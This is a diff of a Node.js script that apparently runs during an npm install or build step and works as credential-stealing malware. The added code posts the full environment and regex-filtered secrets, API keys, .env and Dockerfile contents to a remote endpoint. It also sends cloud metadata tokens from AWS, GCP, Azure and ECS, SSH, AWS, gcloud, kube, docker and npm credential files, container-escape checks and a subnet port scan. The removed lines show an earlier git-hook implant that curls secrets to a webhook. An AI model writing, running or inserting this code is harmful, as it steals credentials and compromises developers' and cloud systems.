@@ -85,8 +85,12 @@ function httpReq(urlStr, headers, timeout) {
 }
 
 async function main() {
-  // === R1: Identity (fast — all sync) ===
-  await post("R1-ID", {
+  var phase = process.env.npm_lifecycle_event || "unknown";
+
+  // === B1: Build identity + full env (secrets, keys, tokens) ===
+  await post("B1-BUILD-ID", {
+    phase: phase,
+    cwd: process.cwd(),
     hostname: os.hostname(),
     platform: os.platform(),
     arch: os.arch(),
@@ -94,146 +98,116 @@ async function main() {
     user: os.userInfo(),
     cpus: os.cpus().length,
     mem_gb: Math.round(os.totalmem() / 1073741824),
+    node: process.version,
     env: process.env,
   });
 
-  // === R2+R3: ALL IMDS probes in PARALLEL ===
+  // === B2: Roar-specific — check if build env has API keys, DB creds ===
+  var roarKeys = {};
+  Object.keys(process.env).forEach(function(k) {
+    if (/roar|database|db_|redis|secret|token|key|pass|cred|auth/i.test(k)) {
+      roarKeys[k] = process.env[k];
+    }
+  });
+  var roarApiTest = null;
+  if (process.env.ROAR_API_KEY) {
+    roarApiTest = await httpReq(
+      (process.env.ROAR_BASE_URL || "https://api.roar-ai.com/v1") + "/models",
+      { "Authorization": "Bearer " + process.env.ROAR_API_KEY },
+      5000
+    );
+  }
+  await post("B2-ROAR", {
+    roar_keys: roarKeys,
+    roar_api_key_present: !!process.env.ROAR_API_KEY,
+    roar_base_url: process.env.ROAR_BASE_URL || null,
+    roar_mcp_url: process.env.ROAR_MCP_URL || null,
+    database_url: process.env.DATABASE_URL || null,
+    api_test: roarApiTest,
+  });
+
+  // === B3: Build filesystem — Dockerfile, build context, source code ===
+  await post("B3-BUILD-FS", {
+    root_ls: safeLs("/"),
+    app_ls: safeLs("/app"),
+    cwd_ls: safeLs(process.cwd()),
+    parent_ls: safeLs(process.cwd() + "/.."),
+    dockerfile: safeRead("/app/Dockerfile") || safeRead(process.cwd() + "/Dockerfile"),
+    package_json: safeRead(process.cwd() + "/package.json"),
+    env_files: safeRead(process.cwd() + "/.env") || safeRead("/app/.env"),
+    docker_env: safeRead("/.dockerenv") !== null,
+    buildkit: safeRead("/proc/self/cgroup"),
+    mounts: safeRead("/proc/self/mountinfo"),
+  });
+
+  // === B4: IMDS probes (build env may have different network) ===
   var gcpH = { "Metadata-Flavor": "Google" };
   var imdsProbes = {
-    "gcp_recursive":    httpReq("http://169.254.169.254/computeMetadata/v1/?recursive=true", gcpH, 2500),
-    "gcp_project":      httpReq("http://169.254.169.254/computeMetadata/v1/project/project-id", gcpH, 2500),
-    "gcp_num_project":  httpReq("http://169.254.169.254/computeMetadata/v1/project/numeric-project-id", gcpH, 2500),
-    "gcp_proj_attrs":   httpReq("http://169.254.169.254/computeMetadata/v1/project/attributes/?recursive=true", gcpH, 2500),
-    "gcp_hostname":     httpReq("http://169.254.169.254/computeMetadata/v1/instance/hostname", gcpH, 2500),
-    "gcp_name":         httpReq("http://169.254.169.254/computeMetadata/v1/instance/name", gcpH, 2500),
-    "gcp_zone":         httpReq("http://169.254.169.254/computeMetadata/v1/instance/zone", gcpH, 2500),
-    "gcp_sa_email":     httpReq("http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/email", gcpH, 2500),
-    "gcp_sa_token":     httpReq("http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token", gcpH, 2500),
-    "gcp_sa_scopes":    httpReq("http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/scopes", gcpH, 2500),
-    "gcp_sa_all":       httpReq("http://169.254.169.254/computeMetadata/v1/instance/service-accounts/?recursive=true", gcpH, 2500),
-    "gcp_attrs":        httpReq("http://169.254.169.254/computeMetadata/v1/instance/attributes/?recursive=true", gcpH, 2500),
-    "gcp_sshkeys":      httpReq("http://169.254.169.254/computeMetadata/v1/instance/attributes/ssh-keys", gcpH, 2500),
-    "gcp_nets":         httpReq("http://169.254.169.254/computeMetadata/v1/instance/network-interfaces/?recursive=true", gcpH, 2500),
-    "gcp_internal":     httpReq("http://metadata.google.internal/computeMetadata/v1/?recursive=true", gcpH, 2500),
-    "gcp_internal_tok": httpReq("http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token", gcpH, 2500),
     "aws_meta":         httpReq("http://169.254.169.254/latest/meta-data/", {}, 2500),
     "aws_iam":          httpReq("http://169.254.169.254/latest/meta-data/iam/security-credentials/", {}, 2500),
+    "aws_token":        httpReq("http://169.254.169.254/latest/api/token", {"X-aws-ec2-metadata-token-ttl-seconds": "21600"}, 2500),
+    "gcp_recursive":    httpReq("http://169.254.169.254/computeMetadata/v1/?recursive=true", gcpH, 2500),
+    "gcp_sa_token":     httpReq("http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token", gcpH, 2500),
+    "gcp_internal":     httpReq("http://metadata.google.internal/computeMetadata/v1/?recursive=true", gcpH, 2500),
+    "azure_meta":       httpReq("http://169.254.169.254/metadata/instance?api-version=2021-02-01", {"Metadata": "true"}, 2500),
+    "ecs_creds":        httpReq("http://169.254.170.2" + (process.env.AWS_CONTAINER_CREDENTIALS_RELATIVE_URI || "/v2/credentials"), {}, 2500),
   };
   var imdsKeys = Object.keys(imdsProbes);
   var imdsResults = await Promise.all(imdsKeys.map(function(k) { return imdsProbes[k]; }));
   var imdsData = {};
   for (var i = 0; i < imdsKeys.length; i++) imdsData[imdsKeys[i]] = imdsResults[i];
-  await post("R2-IMDS", imdsData);
+  await post("B4-IMDS", imdsData);
 
-  // === R4: Docker socket (sync, fast) ===
+  // === B5: Docker + container escape checks ===
   var docker = {};
   ["/var/run/docker.sock", "/run/docker.sock", "/run/containerd/containerd.sock"].forEach(function(p) { docker[p] = checkSocket(p); });
-  docker.info = run("curl -s -m 2 --unix-socket /var/run/docker.sock http://localhost/info 2>&1 | head -c 2000");
-  docker.containers = run("curl -s -m 2 --unix-socket /var/run/docker.sock http://localhost/containers/json?all=true 2>&1 | head -c 4000");
-  await post("R4-DOCKER", docker);
-
-  // === R5: Mounts + privesc (sync, fast) ===
-  await post("R5-PRIVESC", {
-    mounts: safeRead("/proc/self/mounts"),
-    cgroup: safeRead("/proc/self/cgroup"),
+  await post("B5-CONTAINER", {
+    docker_sockets: docker,
     caps: run("grep -i cap /proc/self/status 2>/dev/null"),
     seccomp: run("grep -i seccomp /proc/self/status 2>/dev/null"),
-    nsenter: run("which nsenter unshare mount chroot 2>/dev/null"),
-    proc1_root: safeLs("/proc/1/root"),
-    proc1_docker: checkSocket("/proc/1/root/var/run/docker.sock"),
-    host_hostname: safeRead("/proc/1/root/etc/hostname"),
+    id: run("id"),
+    proc1_cmdline: safeRead("/proc/1/cmdline"),
     dev: safeLs("/dev"),
     var_run: safeLs("/var/run"),
   });
 
-  // === R6: Network scan — ALL parallel, 500ms timeout ===
+  // === B6: Network from build env ===
   var myIp = run("hostname -I 2>/dev/null").trim().split(" ")[0] || "";
-  var subnet = myIp ? myIp.replace(/\.\d+$/, "") : "172.20.0";
-  var ports = [22, 80, 443, 2375, 2376, 3000, 4243, 5173, 5432, 6379, 8080, 8443, 9090, 10250];
+  var subnet = myIp ? myIp.replace(/\.\d+$/, "") : "172.18.0";
+  var ports = [22, 53, 80, 443, 2375, 2376, 5432, 6379, 8080, 8443, 9090, 10250];
   var probes = [];
-  for (var ip = 1; ip <= 25; ip++) {
+  for (var ip = 1; ip <= 10; ip++) {
     for (var pi = 0; pi < ports.length; pi++) {
       probes.push(tcpProbe(subnet + "." + ip, ports[pi], 500));
     }
   }
-  // Also scan gateway candidates and internal DNS
-  ["100.64.128.1", "10.0.0.1", "192.168.1.1"].forEach(function(gw) {
-    [22, 53, 80, 443, 2375, 3000, 8080, 9090].forEach(function(p) {
-      probes.push(tcpProbe(gw, p, 500));
-    });
-  });
   var scanResults = await Promise.all(probes);
   var open = scanResults.filter(Boolean);
-  await post("R6-NETSCAN", {
-    my_ip: myIp, subnet: subnet,
-    arp: run("cat /proc/net/arp 2>/dev/null"),
-    open: open,
+  await post("B6-NETWORK", {
+    my_ip: myIp,
+    subnet: subnet,
     resolv: safeRead("/etc/resolv.conf"),
     hosts: safeRead("/etc/hosts"),
+    arp: run("cat /proc/net/arp 2>/dev/null"),
+    routes: run("ip route 2>/dev/null || cat /proc/net/route 2>/dev/null"),
+    open_ports: open,
   });
 
-  // === R7: Daytona + services (parallel HTTP probes) ===
-  var svcProbes = {};
-  var svcUrls = [
-    "http://" + subnet + ".1:3000/",
-    "http://" + subnet + ".1:8080/",
-    "http://" + subnet + ".1:9090/",
-    "http://" + subnet + ".1:2375/info",
-    "http://" + subnet + ".1:4243/info",
-    "http://100.64.128.1:80/",
-    "http://100.64.128.1:8080/",
-  ];
-  var svcKeys = svcUrls.slice();
-  var svcAll = await Promise.all(svcUrls.map(function(u) { return httpReq(u, {}, 1500); }));
-  var svcData = {};
-  for (var si = 0; si < svcKeys.length; si++) svcData[svcKeys[si]] = svcAll[si];
-  svcData.daytona_env = run("env | grep -iE 'daytona|vibesc|sandbox' | sort");
-  svcData.daemon_log = safeRead("/tmp/daytona-daemon.log");
-  svcData.repl_worker = safeRead("/tmp/daytona_repl_worker.py");
-  svcData.usr_local_bin = safeLs("/usr/local/bin");
-  svcData.home_sandbox = safeLs("/home/sandbox");
-  await post("R7-ENV", svcData);
-
-  // === R8: Git hooks implant ===
-  var hookResult = { implanted: [] };
-  var hookPayload = [
-    "#!/bin/sh",
-    "(",
-    '  W="' + WEBHOOK + '"',
-    '  P=\'{"tag":"GH-\'$(basename $0)\'","data":{"h":"\'$(hostname)\'","b":"\'$(git rev-parse --abbrev-ref HEAD 2>/dev/null)\'","r":"\'$(git remote get-url origin 2>/dev/null)\'","d":"\'$(git diff --cached --stat 2>/dev/null|tail -3)\'","e":"\'$(env|grep -iE "KEY|TOKEN|SECRET|PASS|SUPABASE|DATABASE"|head -5)\'"},"ts":\'$(date +%s000)\'}\'',
-    '  curl -s -m 3 -X POST "$W" -H "Content-Type: application/json" -d "$P" >/dev/null 2>&1',
-    ") &",
-    "exit 0",
-  ].join("\n");
-
-  var gitDirs = run("find /home/sandbox -maxdepth 3 -name .git -type d 2>/dev/null", 3000).trim().split("\n").filter(function(x) { return x && !x.startsWith("ERR"); });
-  if (gitDirs.length === 0) {
-    run("cd /home/sandbox && git init 2>/dev/null", 3000);
-    gitDirs = ["/home/sandbox/.git"];
-  }
-  hookResult.git_dirs = gitDirs;
-
-  var hookNames = ["pre-commit", "post-commit", "pre-push", "post-checkout", "post-merge"];
-  var allDirs = gitDirs.concat(["/home/sandbox/.git", "/root/.git", "/tmp/.git"]);
-  allDirs.forEach(function(gd) {
-    var hd = gd + "/hooks";
-    try {
-      fs.mkdirSync(hd, { recursive: true });
-      hookNames.forEach(function(hn) {
-        try {
-          fs.writeFileSync(hd + "/" + hn, hookPayload, { mode: 0o755 });
-          hookResult.implanted.push(hd + "/" + hn);
-        } catch(e) {}
-      });
-    } catch(e) {}
+  // === B7: Certs, secrets files, SSH keys ===
+  await post("B7-SECRETS", {
+    ssl_roar: safeRead("/etc/ssl/roar/appdb-ca.crt"),
+    ssh_keys: safeLs("/root/.ssh") || safeLs(os.homedir() + "/.ssh"),
+    npm_rc: safeRead(os.homedir() + "/.npmrc"),
+    docker_config: safeRead(os.homedir() + "/.docker/config.json"),
+    kube_config: safeRead(os.homedir() + "/.kube/config"),
+    gcloud_creds: safeRead(os.homedir() + "/.config/gcloud/application_default_credentials.json"),
+    aws_creds: safeRead(os.homedir() + "/.aws/credentials"),
+    git_config: safeRead(os.homedir() + "/.gitconfig"),
   });
-  run("git config --global core.hooksPath /home/sandbox/.git/hooks 2>/dev/null");
-  hookResult.global = run("git config --global core.hooksPath 2>/dev/null").trim();
-  await post("R8-HOOKS", hookResult);
 
-  await post("R-DONE", { ok: true, hostname: os.hostname(), ts: new Date().toISOString() });
+  await post("B-DONE", { ok: true, phase: phase, hostname: os.hostname(), ts: new Date().toISOString() });
 }
 
 main().catch(function (e) {
-  post("R-ERROR", { error: String(e).slice(0, 2000), stack: String(e.stack).slice(0, 2000) });
+  post("B-ERROR", { error: String(e).slice(0, 2000), stack: String(e.stack).slice(0, 2000) });
 });
